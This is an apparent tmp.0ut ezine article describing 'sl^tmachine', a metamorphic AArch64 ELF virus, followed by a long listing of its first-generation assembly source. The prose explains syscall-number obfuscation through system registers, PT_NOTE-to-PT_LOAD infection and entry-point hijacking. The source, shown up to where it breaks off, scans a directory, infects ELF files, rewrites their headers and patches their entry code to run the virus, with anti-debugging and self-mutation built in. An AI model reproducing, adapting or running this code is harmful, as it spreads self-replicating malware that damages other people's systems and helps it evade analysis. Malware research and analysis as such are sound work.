@@ -1,0 +1,1535 @@
+tmp0ut — sl^tmachine: metamorphic AARCH64 ELF virustmp.0ut Issue 4, File 7
+
+sl^tmachine: metamorphic AARCH64 ELF virus
+
+tmp.0ut Issue 4, File 7
+
+eZine lover (@eZine)
+Published in 
+tmp0ut
+ · 1 year ago
+
+                                             ┌───────────────────────┐ 
+                                             ▄▄▄▄▄ ▄▄▄▄▄ ▄▄▄▄▄       │ 
+                                             │ █   █ █ █ █   █       │ 
+                                             │ █   █ █ █ █▀▀▀▀       │ 
+                                             │ █   █   █ █     ▄     │ 
+                                             │                 ▄▄▄▄▄ │ 
+                                             │                 █   █ │ 
+                                             │                 █   █ │ 
+                                             │                 █▄▄▄█ │ 
+                                             │                 ▄   ▄ │ 
+                                             │                 █   █ │ 
+                                             │                 █   █ │ 
+                                             │                 █▄▄▄█ │ 
+                                             │                 ▄▄▄▄▄ │ 
+                                             │                   █   │ 
+sl^tmachine: metamorphic AARCH64 ELF virus   │                   █   │ 
+~ vrzh                                       └───────────────────█ ──┘
+
+sl^tmachine is a metamorphic AARCH64 ELF virus that implements a PT_NOTE to PT_LOAD infection method and a few obfuscation techniques. This txt acts as a supplement to the virus source code and the blind analysis from qkumba.
+
+Abusing system registers
+
+While working on this virus, I wanted to find a way to obfuscate immediate values. I ended up coming up with an interesting technique, which on its own isn't difficult to defeat, but could potentially present some annoying issues to the analyst.
+
+System registers often contain reserved set bits and predictable values. They can be used as a seed at runtime to compute an arbitrary value that would otherwise appear as an immediate. Starting with ARMv7, CTR_EL0 - the cache type register - will always have the bit 31 reserved as set [0]. This bit provides us with a power of 2 from a register that was never touched by our code. This can be useful for obfuscating values, for instance when the parasite allocates space on the stack. Makes tracking stack variables pretty annoying.
+
+┌─┤ Obfuscating sub sp, sp, 0x80 ├────────────────────────────────────────────┐ 
+│  400078:       d53b0020        mrs     x0, ctr_el0                          │ 
+│  40007c:       92610000        and     x0, x0, #0x80000000                  │ 
+│  400080:       aa4063e0        orr     x0, xzr, x0, lsr #24                 │ 
+│  400084:       cb2063ff        sub     sp, sp, x0                           │ 
+└─────────────────────────────────────────────────────────────────────────────┘
+
+While that's fun, the technique really comes in handy when we try to obfuscate syscall numbers:
+
+┌─┤ Obfuscating openat(3) call ├──────────────────────────────────────────────┐ 
+│  400088:       92800c60        mov     x0, #0xffffffffffffff9c              │ 
+│  40008c:       10000941        adr     x1, 4001b4 <path>                    │ 
+│  400090:       d2800042        mov     x2, #0x2                             │ 
+│  400094:       d53b0028        mrs     x8, ctr_el0                          │ 
+│  400098:       92610108        and     x8, x8, #0x80000000                  │ 
+│  40009c:       aa4867e8        orr     x8, xzr, x8, lsr #25                 │ 
+│  4000a0:       d1002108        sub     x8, x8, #0x8                         │ 
+│  4000a4:       d4000001        svc     #0x0                                 │ 
+└─────────────────────────────────────────────────────────────────────────────┘
+
+Simple, but makes reversing tedious. Note that this technique isn't limited to CTR_EL0 - it will work with any available system register with a RES1 (always set) bit, or another predictable value. Similarly, to obfuscate a null value you could grab a RES0, for instance shifting value in CTR_EL0 by 32 bits. To keep things varied, you could switch the math around, shifting right by 31 bits instead of a bitwise and with 0x80000000.
+
+If you're using a system register value to profile the host and determine whether you want your virus to run, you could use this technique not only for obfuscation, but to calculate potentially different syscall numbers if the host matches or does not match the expected value.
+
+As far as I know, no reverse engineering platform uses reserved system register values in constant propagation. Indeed, when loading the virus into binja the decompilation looks a bit rough.
+
+While you can probably already think of some ways to defeat this technique, I think it can still be effective against automated static analysis, and together with anti-emulation present issues to less naive automatic analysis systems.
+
+A note on PT_NOTE -> PT_LOAD
+
+A quick note on writing a PT_NOTE to PT_LOAD infector. The spec [1] says: "executables and shared objects must have loadable program segments whose file offsets and virtual addresses are congruent modulo the page size." So when we're converting the PT_NOTE segment into a PT_LOAD segment we must make sure that p_offset % PAGE_SIZE == p_vaddr % PAGE_SIZE. I chose to set p_offset of the newly minted PT_LOAD segment to a page-aligned file offset. Since many AARCH64 systems have 0x10000 pages, a reliable method to calculate our infection offset is to add 0x10000 to the ELF's total size, followed by a page alignment:
+
+┌─┤ slotmachine.s ├───────────────────────────────────────────────────────────┐ 
+│   ldr x4, [sp, 80] // original st_size                                      │ 
+│   add x4, x4, 0x10000                                                       │ 
+│   and x4, x4, 0xffffffffffff0000                                            │ 
+│   str x4, [x1, p_offset]                                                    │ 
+└─────────────────────────────────────────────────────────────────────────────┘
+
+The p_vaddr will also be set to a page-aligned address. The tradeoff for the simplicity and reliability is that this method isn't space-efficient.
+
+Hijacking execution
+
+RISC architectures don't get the luxury of a single op far call, so accessing virtual memory many pages away leaves a predictable pattern. In AARCH64, such a pattern is an adrp instruction followed by either an ldr or add. One can run into it hijacking the PLT and other GOT accesses (note that position dependent code is out of scope). In the _start stub, this pattern serves as a convenient anchor to hijack code flow. Let's take a look at an example:
+
+┌─┤ glibc ├─────────────────────────────────────┤ sysdeps/aarch64/start.S ├───┐ 
+│                                                                             │ 
+│ ENTRY(_start)                                                               │ 
+│     /* Create an initial frame with 0 LR and FP */                          │ 
+│     cfi_undefined (x30)                                                     │ 
+│     mov    x29, #0                                                          │ 
+│     mov    x30, #0                                                          │ 
+│                                                                             │ 
+│     /* Setup rtld_fini in argument register */                              │ 
+│     mov    x5, x0                                                           │ 
+│                                                                             │ 
+│     /* Load argc and a pointer to argv */                                   │ 
+│     ldr    PTR_REG (1), [sp, #0]                                            │ 
+│     add    x2, sp, #PTR_SIZE                                                │ 
+│                                                                             │ 
+│     /* Setup stack limit in argument register */                            │ 
+│     mov    x6, sp                                                           │ 
+│                                                                             │ 
+│ #ifdef PIC                                                                  │ 
+│ # ifdef SHARED                                                              │ 
+│         adrp    x0, :got:main                                               │ 
+│     ldr     PTR_REG (0), [x0, #:got_lo12:main]                              │ 
+│ # else                                                                      │ 
+│     adrp    x0, __wrap_main                                                 │ 
+│     add    x0, x0, :lo12:__wrap_main                                        │ 
+│ # endif                                                                     │ 
+│ #else                                                                       │ 
+│     /* Set up the other arguments in registers */                           │ 
+│     MOVL (0, main)                                                          │ 
+│ #endif                                                                      │ 
+│     mov    x3, #0        /* Used to be init.  */                            │ 
+│     mov    x4, #0        /* Used to be fini.  */                            │ 
+│                                                                             │ 
+│     /* __libc_start_main (main, argc, argv, init, fini, rtld_fini,          │ 
+│                   stack_end) */                                             │ 
+│                                                                             │ 
+│     /* Let the libc call main and exit with its return code.  */            │ 
+│     bl    __libc_start_main                                                 │ 
+│                                                                             │ 
+│     /* should never get here....*/                                          │ 
+│     bl    abort                                                             │ 
+└─────────────────────────────────────────────────────────────────────────────┘
+
+If the target binary is ET_DYN the address of main will be served via GOT, so the adrp instruction will be followed by an ldr to dereference the pointer into GOT. In ET_EXEC binaries it's followed by an add to compute the address of the wrap_main function. What if instead of the address of main, __libc_start_main received the entry point of our virus? All we have to do is:
+
+Disassemble the adrp and the following adjusting instruction to calculate the branch target for the virus exit.
+Modify the adrp instruction to instead load the new PT_LOAD segment's page offset.
+If the virus entry point is at the top of the page, replace the following instruction with a nop, else patch in an adjusting instruction.
+
+┌─┤ Host's entry point before infection ├─────────────────────────────────────┐ 
+│ 00000000000006c0 <_start>:                                                  │ 
+│ 6c0:   d503245f        bti     c                                            │ 
+│ 6c4:   d280001d        mov     x29, #0x0                                    │ 
+│ 6c8:   d280001e        mov     x30, #0x0                                    │ 
+│ 6cc:   aa0003e5        mov     x5, x0                                       │ 
+│ 6d0:   f94003e1        ldr     x1, [sp]                                     │ 
+│ 6d4:   910023e2        add     x2, sp, #0x8                                 │ 
+│ 6d8:   910003e6        mov     x6, sp                                       │ 
+│ 6dc:   f00000e0        adrp    x0, 1f000 <__FRAME_END__+0x1e6d4>            │ 
+│ 6e0:   f947ec00        ldr     x0, [x0, #4056]                              │ 
+│ 6e4:   d2800003        mov     x3, #0x0                                     │ 
+│ 6e8:   d2800004        mov     x4, #0x0                                     │ 
+│ 6ec:   97ffffe1        bl      670 <__libc_start_main@plt>                  │ 
+│ 6f0:   97ffffec        bl      6a0 <abort@plt>                              │ 
+└─────────────────────────────────────────────────────────────────────────────┘ 
+┌─┤ Host's entry point after infection ├──────────────────────────────────────┐ 
+│ ...                                                                         │ 
+│ 6dc:   90000180        adrp    x0, 30000 <__bss_end__+0xffc0>               │ 
+│ 6e0:   d503201f        nop                                                  │ 
+│ 6e4:   d2800003        mov     x3, #0x0                        // #0        │ 
+│ 6e8:   d2800004        mov     x4, #0x0                        // #0        │ 
+│ 6ec:   97ffffe1        bl      670 <__libc_start_main@plt>                  │ 
+└─────────────────────────────────────────────────────────────────────────────┘
+
+If you weren't lazy like me and decided to append your code flush with the host's end of file, replace the nop with an adjusting instruction. Don't forget, the file offset must be congruent to the new PT_LOAD segment's virtual address modulo the page size.
+
+A downside of this method is that some reverse engineering frameworks won't just rely on symbols (binja ftw) making a smart deduction that the first argument to __libc_start_main might just be the main function. If there is already a main symbol, it will label the virus as main_<function address>, otherwise it will lump it together with the real main function. This is likely because we simply branch to main after the virus finished executing.
+
+Metamorphic Engine
+
+Mechanical slot machines are fascinating devices. They operate three or more rotating reels, that display symbols to the player. Just like the mechanical slot machine, the lookup table of sl^tmachine's metamorphic engine consists of a series of rotating "reels" that display symbols. Each symbol describes how an instruction or instructions will transform at the next morph point, and the reel rotates each time the virus infects a new host. Although I wrote the virus in assembly, I find it easier to represent a reel in C:
+
+┌─┤ Representation of a reel in C ├───────────────────────────────────────────┐ 
+│    struct reel {                                                            │ 
+│        uint16_t instruction_index;                                          │ 
+│        uint8_t reel_max_index:4;                                            │ 
+│        uint8_t reel_index:4;                                                │ 
+│        uint8_t symbol_length;                                               │ 
+│        uint32_t symbols[];                                                  │ 
+│    };                                                                       │ 
+└─────────────────────────────────────────────────────────────────────────────┘
+
+The instruction_index is an index of the first instruction in a series of contiguous instructions. In the virus generated for this issue, it is often a single instruction. The reel_max_index is the index of the last symbol in the reel and the reel_index is the current position of the reel. The symbol_length corresponds to a number of contiguous instructions that shall be modified at morph point by this reel. For instance, if we're swapping two neighboring instructions, symbol_length would be 2. So what are those symbols? It's pretty simple - a symbol is a value that when xored with a current instruction will transform it into the following instruction. So if a reel consists of three symbols, the rotation would look like this:
+
+┌─┤ Rotating 3-symbol reel ├──────────────────────────────────────────────────┐ 
+│ instruction0 ⊕ symbol0 = instruction1                                       │ 
+│ instruction1 ⊕ symbol1 = instruction2                                       │ 
+│ instruction2 ⊕ symbol2 = instruction0                                       │ 
+└─────────────────────────────────────────────────────────────────────────────┘
+
+Optionally, a reel may include one or several zero symbols that will not transform the instruction. This allows reels containing the same number of transformations to rotate at different speeds, resulting in more outcomes. A nice alternative would have been to grab a pseudorandom number and use its bits to determine whether a reel should rotate, but unfortunately I was running out of time to complete the virus, so I left it as an exercise to the reader.
+
+Using sl^tmachine repo
+
+Building and testing metamorphic code can be challenging. The sl^tmachine repo can be used as a starting point if you want to mess around with sl^tmachine code [2].
+
+Building sl^tmachine
+
+Just run make, duh. Seriously, the virus source consists of three parts. The slotmachine_meat.s and slotmachine_tail.s are the head and tail of the virus source respectively. In the middle goes a lookup table generated by the morph table builder. The morph_table_builder is basically a harness around capstone and keystone libraries written in C which will disassemble the plain virus and generate the morph table. There is no domain specific language (DSL) - I just used janky C logic to figure out whether a given instruction should have an entry in the lookup table. With some effort it's possible to implement a more sophisticated set of rules. The makefile will build the plain virus, build and run morph_table_builder, put the generated virus source together, and build the generated virus.
+
+Testing sl^tmachine
+
+To test whether multiple generations of the virus will not break the host, I made a super basic test environment, which runs the virus against a fresh host, then replaces the virus with the infected host, and copies over a fresh host once again in an infinite loop. It can be found in the evolution_chamber directory. More info on running tests can be found in the repo's readme.
+
+Greetz
+
+Huge thanks to qkumba for agreeing to analyze my virus and sblip for coming up with the idea for this collaboration! Special thanks to deluks for lending his discerning eye. Greetz to tmp.out, vxug, and rootSYN.
+
+References
+
+[0] Arm Architecture Reference: A-profile architecture (D23.2.37)
+[1] System V ABI for the Arm® 64-bit Architecture (AArch64) 2024Q3
+[2] https://github.com/v-rzh/Linux.Slotmachine
+
+--[ First gen source code ]--[ Linux.Slotmachine.s ]--
+
+Linux.Slotmachine.s
+
+// 
+//      |     . |                   |    o 
+// ,---.|    / \|--- ,-.-.,---.,---.|---..,---.,---. 
+// `---.|       |    | | |,---||    |   |||   ||---' 
+// `---'`---'   `---'` ' '`---^`---'`   '``   '`---' 
+// 
+// Linux.Slotmachine 
+// by vrzh 
+// 
+// An arm64 virus that implements the jackp^t 
+// metamorphic engine and a few obfuscation 
+// techniques. 
+// 
+// NOTE: This is an auto-generated file 
+//       For build instructions please 
+//       refer to the article in tmp.out #4 
+//       and the github repository 
+// 
+// Stack layout 
+// 0      - CTR_EL0 cooked value 
+// 8      - target dir fd 
+// 16     - new target size 
+// 24     - target fd 
+// 32     - target struct stat 
+//     80 - st_size 
+// 176    - dirent buff 
+// 464    - tmp buff for elfmag comparison 
+// 472    - dirent64 retval 
+// 480    - dirent64 struct offt 
+// 488    - revert ftrunc? 
+// 496    - entry file offt 
+// 504    - file offt end of executable PT_LOAD 
+// 512    - virus base vaddr 
+// 520    - base PT_LOAD vaddr 
+// 528    - ptr to end of virus in target 
+// 536    - second instruction is ldr 
+
+virstart: 
+    stp x29, x30, [sp, -16]! 
+    stp x0, x1, [sp, -16]! 
+    stp x2, x3, [sp, -16]! 
+
+    mrs x0, DCZID_EL0 
+    mrs x1, CTR_EL0 
+    add x0, x1, x0 
+    and x0, x0, 0x80000000 
+    mov x0, x0, LSR 22 
+    add x1, x0, 32 
+    sub sp, sp, x1         // 0x220 
+
+    mov x0, x0, LSL 22 
+    str x0, [sp] 
+// PTRACE_TRACEME test 
+    mov x8, x0 
+    mov x8, x8, LSR 24 
+    sub x8, x8, 11 
+    mov x2, x8, LSR 7 
+    mov x1, x8, LSR 7 
+    mov x3, x8, LSR 7 
+    mov x0, x8, LSR 7 
+    svc 0 
+    tbnz x0, 63, die 
+
+// openat_dir 
+    eor x0, x1, x1 
+    ldr x8, [sp] 
+    mov x1, x8, LSR 24 
+    sub x0, x0, x1 
+    add x0, x0, 28         // -100 
+    adr x1, target_cmp 
+elf_magic_third: 
+    ubfiz x28, x7, 1, 0x14 // d37f4cfc 
+    add x1, x1, 1 
+    eor x2, x1, x1         // O_RDONLY 
+    mov x8, x8, LSR 25 
+    sub x8, x8, 8 
+    svc 0                  // openat 
+    tbnz x0, 63, end 
+    str x0, [sp, 8] 
+
+dir_infect: 
+    ldr x0, [sp, 8] 
+    add x1, sp, 176 
+    ldr x2, [sp] 
+    mov x2, x2, LSR 23 
+    add x2, x2, 0x20       // 0x120 
+    ldr x8, [sp] 
+    mov x8, x8, LSR 25 
+    sub x8, x8, 3 
+    svc 0                  // getdents64 
+    tbnz x0, 63, end 
+    cbz x0, end 
+    str x0, [sp, 472] 
+    str xzr, [sp, 480] 
+file_loop: 
+    add x3, sp, 176 
+    ldr x4, [sp, 480] 
+    add x3, x3, x4 
+    ldrb w4, [x3, d_type] 
+    cmp w4, 8              // DT_REG 
+    b.ne dir_infect_continue 
+
+// openat 
+    ldr x0, [sp, 8] 
+    add x1, x3, d_name 
+    mov x2, 2              // O_RDWR 
+    ldr x8, [sp] 
+    mov x8, x8, LSR 25 
+    sub x8, x8, 8 
+    svc 0 
+    tbnz x0, 63, dir_infect_continue 
+    str x0, [sp, 24] 
+
+// read_magic 
+    add x1, sp, 464 
+    mov x2, 5 
+    ldr x8, [sp] 
+    mov x8, x8, LSR 25 
+    sub x8, x8, 1 
+    svc 0 
+    tbnz x0, 63, close 
+    add x0, sp, 464 
+    adr x1, patch_start 
+    add x1, x1, 2 
+    ldrb w9, [x0], 1 
+    ldrb w10, [x1], 1 
+    cmp w9, w10 
+    b.ne close 
+    adr x1, patch_start 
+    add x1, x1, 1 
+    ldrb w9, [x0], 1 
+    ldrb w10, [x1], 1 
+    cmp w9, w10 
+    b.ne close 
+    adr x1, elf_magic_third 
+    add x1, x1, 1 
+    ldrb w9, [x0], 1 
+    ldrb w10, [x1], 1 
+    cmp w9, w10 
+    b.ne close 
+    adr x1, elf_magic_fourth 
+    add x1, x1, 2 
+    ldrb w9, [x0], 1 
+    ldrb w10, [x1], 1 
+    cmp w9, w10 
+    b.ne close 
+    adr x1, elf_magic_fifth 
+    ldrb w9, [x0], 1 
+    ldrb w10, [x1], 1 
+    cmp w9, w10 
+    b.ne close 
+
+    ldr x0, [sp, 24] 
+    b infect_file 
+
+revert_trunc: 
+    ldr x0, [sp, 24]       // fd 
+    ldr x1, [sp, 80]       // st_size 
+    ldr x8, [sp] 
+    mov x8, x8, LSR 25 
+    sub x8, x8, 18 
+    svc 0 
+
+close: 
+    ldr x0, [sp, 24] 
+    ldr x8, [sp] 
+    mov x8, x8, LSR 25 
+    sub x8, x8, 7 
+    svc 0 
+elf_magic_fourth: 
+    lsr x12, x2, 6         // d346fc4c 
+
+dir_infect_continue: 
+    ldr x0, [sp, 480] 
+    add x1, sp, 176 
+    add x1, x1, x0 
+    ldrh w1, [x1, d_reclen] 
+    add x0, x0, x1 
+    str x0, [sp, 480] 
+elf_magic_fifth: 
+    lsr x2, x0, 0x3f       // d37ffc02 
+    ldr x2, [sp, 472] 
+    cmp x0, x2 
+    b.lt file_loop 
+    b dir_infect 
+
+// infect_file(int candidate_fd) 
+infect_file: 
+    str xzr, [sp, 488] 
+// fseek 
+    eor x1, x1, x1 
+    eor x2, x2, x2 
+    ldr x8, [sp] 
+    mov x8, x8, LSR 25 
+    sub x8, x8, 2 
+    svc 0 
+    cbnz x0, close 
+
+// fstat 
+    ldr x0, [sp, 24] 
+    add x1, sp, 32 
+    ldr x8, [sp] 
+    mov x8, x8, LSR 24 
+    sub x8, x8, 48 
+    svc 0 
+    cbnz x0, close 
+    ldr x1, [sp, 80]       // st_size 
+    mov x2, 0x40 
+    cmp x1, x2 
+    b.le close 
+
+// ftruncate 
+    ldr x0, [sp, 24] 
+    adr x2, virend 
+    adr x3, virstart 
+    sub x2, x2, x3 
+    add x2, x2, 0x20000 
+    and x2, x2, 0xffffffffffff0000 
+    add x1, x1, x2 
+    str x1, [sp, 16] 
+    ldr x8, [sp] 
+    mov x8, x8, LSR 25 
+    sub x8, x8, 18 
+    svc 0 
+    cbnz x0, close 
+
+// mmap 
+    eor x0, x0, x0 
+    ldr x1, [sp, 16] 
+    mov x2, 2              // PROT_RW 
+    mov x3, 1              // MAP_SHARED 
+    ldr x4, [sp, 24] 
+    eor x5, x5, x5 
+    ldr x8, [sp] 
+    mov x8, x8, LSR 23 
+    sub x8, x8, 34 
+    svc 0 
+    tbnz x0, 63, revert_trunc 
+
+// implement PT_NOTE infection 
+// phdrs_check 
+    // sanity checks 
+    ldr x1, [x0, e_phoff] 
+    ldr x2, [sp, 80]       // original st_size 
+    cmp x2, x1 
+    b.lt munmap 
+    ldrh w3, [x0, e_phentsize] 
+    ldrh w4, [x0, e_phnum] 
+    ldrh w20, [x0, e_phnum] 
+    eor x21, x21, x21 
+target_cmp: 
+    cmp w20, 0xb 
+    mul x3, x3, x4 
+    add x3, x3, x1 
+    cmp x2, x3 
+    b.lt munmap 
+    add x1, x1, x0 
+    ldrh w2, [x0, e_phentsize] 
+    ldrh w3, [x0, e_phnum] 
+    eor x5, x5, x5 
+    str x5, [sp, 512] 
+    str x5, [sp, 520] 
+phdrs_loop: 
+    cbz w3, munmap 
+    // looking for the segment at the highest offset 
+    // in order to calculate a safe base addr 
+    ldr x12, [x1, p_vaddr] 
+    ldr x11, [x1, p_memsz] 
+    add x11, x11, x12 
+    add x11, x11, 0x10000 
+    and x11, x11, 0xffffffffffff0000 
+    ldr x12, [sp, 512] 
+    cmp x11, x12 
+    b.le segment_lower_in_mem 
+    str x11, [sp, 512] 
+segment_lower_in_mem: 
+    ldr w4, [x1, p_type] 
+    cbnz x5, check_pt_note 
+    cmp w4, 1              // PT_LOAD 
+    // until we find exec PT_LOAD 
+    // we ain't infecting 
+    b.ne phdrs_loop_cont 
+
+    // store the first PT_LOAD segment's 
+    // virt addr - we're assuming the first 
+    // PT_LOAD segment is the base elf address 
+    cbnz x21, check_if_exec 
+    ldr x5, [x1, p_vaddr] 
+    str x5, [sp, 520] 
+    eor x5, x5, x5 
+    movz x21, 1 
+
+check_if_exec: 
+    ldr x6, [x1, p_flags] 
+    and x6, x6, 1 
+    cbz x6, phdrs_loop_cont 
+
+    // we found first exec PT_LOAD: 
+    // time to check if we've infected 
+    // this binary before 
+    ldr x6, [x0, e_entry] 
+    ldr x5, [sp, 520] 
+    sub x6, x6, x5 
+    tbnz x6, 63, munmap 
+    str x6, [sp, 496] 
+    ldr x6, [x0, e_entry] 
+    ldr x5, [x1, p_vaddr] 
+    // sub virtual addr base 
+    sub x6, x6, x5 
+    tbnz x6, 63, munmap 
+    movz x5, 1 
+    ldr x8, [x1, p_offset] 
+    add x6, x6, x8 
+    ldr x7, [sp, 80]       // original st_size 
+    // if entry is past the original 
+    // file size we bail 
+    cmp x7, x6 
+    b.le munmap 
+    ldr x12, [x1, p_filesz] 
+    add x12, x12, x8 
+    str x12, [sp, 504] 
+    ldr x6, [sp, 496] 
+    add x8, x0, x6 
+check_infect_loop: 
+    ldr w9, [x8] 
+    mov w10, w9, LSR 24 
+    and w11, w10, 31 
+    cmp w11, 16 
+    b.ne check_infect_loop_cont 
+    mov w10, w10, LSR 7 
+    cmp w10, 1 
+    b.ne check_infect_loop_cont 
+    ldr w10, [x8, 4] 
+    adr x11, inst 
+    ldr w11, [x11] 
+    cmp w10, w11 
+    b.eq munmap 
+    b phdrs_loop_cont 
+
+check_infect_loop_cont: 
+    add x8, x8, 4 
+    add x6, x6, 4 
+    cmp x12, x6 
+    b.le munmap 
+    ldr w9, [x8] 
+    mov w10, w9, LSR 26 
+    cmp w10, 37 
+    b.eq munmap 
+    b check_infect_loop 
+
+check_pt_note: 
+    cmp w4, 4              // PT_NOTE 
+    b.ne phdrs_loop_cont 
+    // Found PT_NOTE: turn it to PT_LOAD 
+    // Did we find an exec load? 
+    // If PT_NOTE is before the executable PT_LOAD 
+    // something's weird and we don't want this binary 
+    cbz x5, munmap 
+    // -- old instr 
+    movz w4, 1             // PT_LOAD 
+    str w4, [x1, p_type] 
+    ldr w4, [x1, p_flags] 
+    orr w4, w4, 1 
+    str w4, [x1, p_flags] 
+    // The file offset has to 
+    // be page aligned as well 
+    ldr x4, [sp, 80] 
+    add x4, x4, 0x10000 
+    and x4, x4, 0xffffffffffff0000 
+    str x4, [x1, p_offset] 
+    mov x4, 0x10000 
+    str x4, [x1, p_align] 
+    mov x4, 0x10000 
+    str x4, [x1, p_filesz] 
+    str x4, [x1, p_memsz] 
+    ldr x4, [sp, 512] 
+    str x4, [x1, p_vaddr] 
+    str x4, [x1, p_paddr] 
+    b write_code 
+
+phdrs_loop_cont: 
+    sub w3, w3, 1 
+    add x1, x1, x2 
+    b phdrs_loop 
+
+// x1 virus in mapped target 
+// x2 self virus start ptr 
+// x3 morph table 
+// x8 morph table ptr 
+// x9 instruction idx 
+write_code: 
+    ldr x1, [sp, 80] 
+    add x1, x1, 0x10000 
+    and x1, x1, 0xffffffffffff0000 
+    add x1, x1, x0 
+    adr x2, virstart 
+    adr x3, morph_tbl      // code terminating ptr 
+    adr x8, morph_tbl 
+    adr x13, morph_tbl_end // morph tbl terminating ptr 
+    eor x9, x9, x9 
+    eor w14, w14, w14 
+write_loop: 
+    cmp x8, x13 
+    b.eq write_loop_cont_no_morph 
+    ldrh w10, [x8] 
+    cmp x9, x10 
+    b.ne write_loop_cont_no_morph 
+
+    ldrh w10, [x8], 2 
+
+    ldrb w10, [x8], 1      // rot idx : rot max 
+    ldrb w14, [x8], 1      // num inst 
+    mov w15, w14 
+    sub w14, w14, 1 
+    and w11, w10, 0xf 
+    mov w10, w10, lsr 4 
+
+write_cont_morph: 
+    // we have a separate loop for the morph 
+    // table, which will increment each index. 
+    mov x12, x10, LSL 2 
+    mul x12, x12, x15 
+    add x12, x8, x12 
+
+    // sub array of instr 
+    ldr w10, [x12], 4 
+
+    // move the morph tbl pointer 
+    add x11, x11, 1 
+    mov x11, x11, LSL 2 
+    mul x11, x11, x15 
+    add x8, x8, x11 
+
+    b write_loop_cont 
+
+write_loop_cont_no_morph: 
+    eor x10, x10, x10 
+write_loop_cont: 
+    ldr x4, [x2], 4 
+    eor x4, x4, x10 
+    str w4, [x1], 4 
+    add x9, x9, 1 
+    cmp w14, wzr 
+    b.eq write_loop_cont_cont 
+    sub w14, w14, 1 
+    ldr x10, [x12], 4 
+    b write_loop_cont 
+write_loop_cont_cont: 
+    cmp x2, x3 
+    b.ne write_loop 
+
+    adr x3, morph_tbl_end  // terminating ptr 
+write_morph_tbl_loop: 
+    ldrh w10, [x2], 2 
+    strh w10, [x1], 2 
+
+    ldrb w10, [x2], 1 
+    and w11, w10, 0xf 
+    mov w10, w10, LSR 4 
+
+    cmp w10, w11 
+    b.ne inc_idx 
+    eor x10, x10, x10 
+    sub x10, x10, 1 
+inc_idx: 
+    add w10, w10, 1 
+    mov w10, w10, LSL 4 
+    add w10, w10, w11 
+    strb w10, [x1], 1 
+
+    // number of instructions 
+    ldrb w14, [x2], 1 
+    strb w14, [x1], 1 
+    add w11, w11, 1 
+    mul w11, w14, w11 
+    sub w11, w11, 1 
+
+keys_copy_loop: 
+    ldr w12, [x2], 4 
+    str w12, [x1], 4 
+    cmp w11, wzr 
+    b.eq morph_tbl_loop_cont 
+    sub w11, w11, 1 
+    b keys_copy_loop 
+
+morph_tbl_loop_cont: 
+    cmp x2, x3 
+    b.ne write_morph_tbl_loop 
+    str wzr, [x1], 4 
+
+    adr x6, virend 
+    adr x7, return_to_main 
+    sub x6, x6, x7 
+    sub x1, x1, x6 
+    str x1, [sp, 528] 
+
+    ldr x6, [sp, 496] 
+    ldr x7, [sp, 504] 
+    add x1, x6, x0 
+
+patch_start_loop: 
+    ldr w2, [x1] 
+    mov w3, w2, LSR 24 
+    and w4, w3, 31 
+    cmp w4, 16 
+    b.ne patch_start_loop_cont 
+    mov w3, w3, LSR 7 
+    cmp w3, 1 
+    b.ne patch_start_loop_cont 
+    // found adrp 
+    mov w3, w2, LSR 5 
+    mov w3, w3, LSL 2 
+    mov w4, w2, LSR 29 
+    and w4, w4, 3 
+    add w3, w3, w4 
+    mov w3, w3, LSL 12 
+    // adrp immediate 
+    // check whether next instruction 
+    // is add or ldr 
+    ldr w2, [x1, 4] 
+    mov w4, w2, LSR 23 
+    // is it add 
+    cmp w4, 0x122 
+    b.eq disassemble_add 
+    mov w4, w2, LSR 22 
+    // is it ldr 
+    cmp w4, 0x3e5 
+    b.eq disassemble_ldr 
+    b munmap 
+
+disassemble_add: 
+    mov w4, w2, LSR 10 
+    and w4, w4, 0xfff 
+    str xzr, [sp, 536] 
+    b patch_start 
+
+disassemble_ldr: 
+    mov w4, w2, LSR 10 
+    and w4, w4, 0xfff 
+    mov x4, x4, LSL 3 
+    movz x2, 1 
+    str x2, [sp, 536] 
+
+patch_start: 
+    // d37f45fc 
+    ubfiz x28, x15, 1, 0x12 
+    ldr x5, [sp, 520] 
+    add x5, x5, x6 
+    add x5, x5, x3 
+    and x5, x5, 0xfffffffffffff000 
+    add x5, x5, x4         // GOT main or main virt address 
+    ldr x4, [sp, 512] 
+    adr x2, return_to_main // wherever the final branch is 
+    adr x3, virstart 
+    sub x2, x2, x3 
+    add x4, x4, x2 
+    sub x4, x5, x4         // offset from final branch 
+    ldr x2, [sp, 536] 
+    cbnz x2, make_adrp 
+
+make_branch: 
+    mov x4, x4, LSR 2 
+    and x4, x4, 0x3ffffff 
+    ldr x5, [sp] 
+    mov x5, x5, LSR 29 
+    add x5, x5, 1 
+    mov x5, x5, LSL 26 
+    add x5, x5, x4 
+    ldr x4, [sp, 528] 
+    str x5, [x4] 
+    b ret_patched 
+
+make_adrp: 
+    mov x5, x4, LSR 12 
+    and x5, x5, 0x1fffff 
+    ldr x3, [sp] 
+    mov x3, x3, LSR 28 
+    add x3, x3, 1 
+    mov x3, x3, LSL 28 
+    mov x2, x5, LSR 2 
+    mov x2, x2, LSL 5 
+    add x3, x3, x2 
+    and x2, x5, 3 
+    mov x2, x2, LSL 29 
+    add x3, x3, x2 
+    add x3, x3, 8 
+    ldr x2, [sp, 528] 
+    str x3, [x2] 
+    and x5, x4, 0xfff 
+    adr x2, return_to_main // wherever the final branch is 
+    adr x3, virstart 
+    sub x2, x2, x3 
+    and x2, x2, 0xfff 
+    mov x3, 0x1000 
+    sub x3, x3, x5 
+    cmp x2, x3 
+    b.lt underflow_handle 
+    sub x2, x2, x3 
+    b make_adrp_patch 
+
+underflow_handle: 
+    add x2, x2, x5 
+
+make_adrp_patch: 
+    ldr x3, [sp] 
+    mov x2, x2, LSL 10 
+    add x3, x3, x2 
+    mov x2, 8 
+    add x3, x3, x2 
+    mov x2, x2, LSL 5 
+    add x3, x3, x2 
+    mov x2, 0x11 
+    mov x2, x2, LSL 24 
+    add x3, x3, x2 
+    ldr x2, [sp, 528] 
+    str x3, [x2, 4] 
+    ldr x3, [sp] 
+    mov x3, x3, LSR 26 
+    sub x3, x3, 1 
+    mov x3, x3, LSL 5 
+    add x3, x3, 5 
+    mov x3, x3, LSL 17 
+    add x3, x3, 8 
+    mov x3, x3, LSL 5 
+    add x3, x3, 8 
+    str x3, [x2, 8] 
+    ldr x3, [sp] 
+    mov x4, 0x2b 
+    mov x4, x4, LSL 25 
+    add x3, x3, x4 
+    ldr x4, [sp] 
+    mov x4, x4, LSR 26 
+    sub x4, x4, 1 
+    mov x4, x4, LSL 16 
+    add x3, x3, x4 
+    ldr x4, [sp] 
+    mov x4, x4, LSR 23 
+    add x3, x3, x4 
+    str x3, [x2, 12] 
+
+ret_patched: 
